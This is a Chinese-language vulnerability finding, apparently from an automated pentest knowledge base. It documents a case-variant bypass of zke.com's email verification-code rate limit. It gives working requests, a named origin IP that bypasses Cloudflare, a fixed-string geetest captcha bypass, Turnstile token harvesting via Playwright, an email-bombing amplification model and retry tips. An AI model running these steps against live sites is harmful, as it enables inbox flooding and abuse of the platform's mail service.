@@ -1,0 +1,98 @@
+# zke.com 邮箱验证码发码频控：键 = 提交的邮箱原始字符串（大小写敏感）→ 大小写变体绕过
+
+## 0. 一句话判据
+`POST /fe-ex-api/v4/common/emailValidCode` 的「Send too frequently」频控以**提交的邮箱原始字符串**为计数键，
+而账号查找**大小写不敏感**：同一账号的小写形式与全大写形式可在同一秒各发一封验证码且都返回 `code 0`；
+只有重复**完全相同**的字符串才被 `10005` 拦。同一字符串换新 ticket 仍被拦 ⇒ 键不是 ticket、也不是账号。
+N 个字符的本地部分有 2^N 种大小写组合，可对同一收件箱持续发码（邮件轰炸 / 发信配额放大）。
+
+与同目标另一条同源缺陷（登录锁定键同样取原始邮箱字符串，见 KB `zke-login-lockout-email-case-variant-bypass-anon-dos`，id 25499）
+是**同一根因的两个入口**：那边影响口令尝试次数，这边影响发码频率。修一处不改另一处，说明是各处手写 key 造成的系统性问题。
+
+## 1. 前置条件
+- 一个**自控邮箱**及其收件箱（本轮用一次性邮箱服务；uid 与信箱均可弃用）。不要对真实用户连发。
+- **Cloudflare Turnstile**：站点 `https://www.zke.com`，sitekey `0x4AAAAAAA5fRmebbAnNCk6u`。
+  每发一枚，一次性、约 5 分钟有效。取票（Xvfb + headful Chromium + Playwright）：
+  ```python
+  # 打开 https://www.zke.com（headful、无 --enable-automation），页内执行：
+  #   const d=document.createElement('div'); document.body.appendChild(d);
+  #   window.__wid = turnstile.render(d, {sitekey:'0x4AAAAAAA5fRmebbAnNCk6u', appearance:'always'});
+  # 点复选框，轮询 turnstile.getResponse(window.__wid) 取 token
+  ```
+  纯脚本 / 无浏览器无法过 Turnstile，这是唯一硬前置（前序的 step_one 也要一枚）。
+- 直连源站并保留 Host（站点在 Cloudflare/AWS ELB 后）：
+  `curl --noproxy '*' --resolve www.zke.com:443:<源站IP>`，python 用 `requests(trust_env=False)`。
+  走本机代理/TUN 会拿到中间层回包 → 全假阴性。
+
+## 2. 取 ticket（step_one）—— 两个大小写写法各取一枚
+```http
+POST /fe-ex-api/v4/user/reset_password_step_one HTTP/1.1
+Host: www.zke.com
+Content-Type: application/json
+
+{"email":"<self-mail>@<mail-provider>","verificationType":"3",
+ "geetest_challenge":"sys_conf_validate","geetest_seccode":"sys_conf_validate",
+ "geetest_validate":"sys_conf_validate","cloudFlareToken":"<fresh Turnstile>"}
+```
+回显：
+```json
+200 {"code":"0","msg":"Success","data":{"isGoogleAuth":"1","token":"<T1>"}}
+```
+把 `email` 换成 `<SELF-MAIL>@<MAIL-PROVIDER>`（全大写，域名一起大写）再发一次：
+```json
+200 {"code":"0","msg":"Success","data":{"isGoogleAuth":"1","token":"<T2>"}}
+```
+两次都 `code 0` 且 `isGoogleAuth:"1"` ⇒ 账号存在且**大小写不敏感地被解析到同一账号**，但拿到两枚独立 ticket。
+
+> 备注：本轮实测 `geetest_*` 三字段传固定串 `sys_conf_validate` 即可通过，只有 `cloudFlareToken` 需要真实值。
+> 这是该版本 BFF 的现状，换环境时先复核一次，别当成通用结论。
+
+## 3. 发码（emailValidCode）—— 同一秒两个变体
+```http
+POST /fe-ex-api/v4/common/emailValidCode HTTP/1.1
+Host: www.zke.com
+Content-Type: application/json
+
+{"token":"<T1>","operationType":"3"}
+```
+→ `{"code":"0","msg":"success"}`　收件箱收到第 1 封（本轮码 776312），收件人为小写形式
+```http
+{"token":"<T2>","operationType":"3"}
+```
+→ `{"code":"0","msg":"success"}`　收件箱收到第 2 封（本轮码 864078），收件人为**全大写形式**
+两封到达同一邮箱的同一收件箱，时间差 < 1 秒，两封验证码互不相同。
+
+## 4. 两个对照（把「键是什么」钉死，缺一不可）
+| 对照 | 请求 | 回显 | 结论 |
+|---|---|---|---|
+| 4a 同一字符串重发 | `{"token":"<T1>","operationType":"3"}`（T1 已用过，但仍有效） | `{"code":"10005","msg":"Send too frequently, try again later"}` | 键是该字符串，**不是 ticket**（同 ticket 首发生效） |
+| 4b 换新 ticket 但字符串不变 | 对全大写邮箱重新 `step_one` 取全新 `<T3>`，立刻发码 | 仍 `{"code":"10005"}` | 换 ticket 不能重置配额，**键也不是 ticket 生命周期** |
+| （可选）换变体再取新 ticket | 对 `MiXeDcAsE@...` 取 `<T4>` 发码 | `code 0` | 变体 = 新桶，确认可放大 |
+
+## 5. 放大模型
+本地部分 L 个字符 ⇒ 大小写组合 2^L 种（域名部分也可变），每个变体首次发码必 `code 0`，同变体第二次起 `10005`。
+即：对**同一个收件箱**可发的验证码邮件数量 ≈ 2^L，且不需要任何账号、Cookie 或会话（只要一枚枚 Turnstile）。
+本轮实测是同一秒连发两封成立，未做全量枚举（避免刷爆自控邮箱与发信配额），
+放大上限按 2^L 推断，未逐变体实测。
+
+## 6. 影响
+- **邮件轰炸**：对任意已知收件箱连续投递官方验证码邮件，污染收件人邮箱、可配合社工（"你的验证码是 X"）。
+- **发信配额/信誉消耗**：验证码邮件走平台事务性发信通道，可拉低域 reputation、消耗日配额，影响正常用户收码。
+- 不是接管类：验证码本身仍是一码一用且绑定 ticket，本条只解决"发得出去、发得多"。
+- 与注册侧「X-Forwarded-For 伪造绕 IP 频控」可叠加，进一步压低单 IP 约束。
+
+## 7. 失败时的常见原因
+- 全大写变体也回 `10005`：说明该后端已对邮箱做 `lower()/trim()` 归一化 —— 本结论在该环境下不成立，
+  改试 `+tag`、前后空格、IDN/Unicode 归一化差异等其它"字符串与账号不等价"的缝隙。
+- 同一秒两发只到一封：收件端去重（Gmail 类折叠/丢弃重复主题）或服务端有二级去重 —— 换两个不同 operationType 或
+  拉开 5~10s 再判，别据此否定频控键结论。
+- 全部 `code 0` 但收件箱一封都没有：打到了错误后端或邮件被拦（缺 `Host`/`Origin`、走了代理、邮箱域被判垃圾域）。
+- 第一次发码就 `10005`：该字符串在测试窗口内已被消耗过，换一个全新变体。
+- Turnstile 相关报错（含 300010）：token 复用/过期，一次一取。
+
+## 8. 溯源
+- task#11 / finding_id=322（vuln_class=logic，severity=low，verdict=verified，status=confirmed）。
+- 2026-11-18 15:36–15:41 UTC，ARTEX 工作机 Linux，直连源站 13.113.110.183（`--resolve` 保留 `Host: www.zke.com`），
+  Playwright headful Chromium 现取 Turnstile。
+- 证据：`/opt/artex/data/tasks/11/i6699/{s4_freq.json,s6_freq2.json,mail_p1c.json,m_6afdc5ed*.json}`。
+- 自控邮箱、ticket、验证码均为一次性 canary，正文已脱敏。
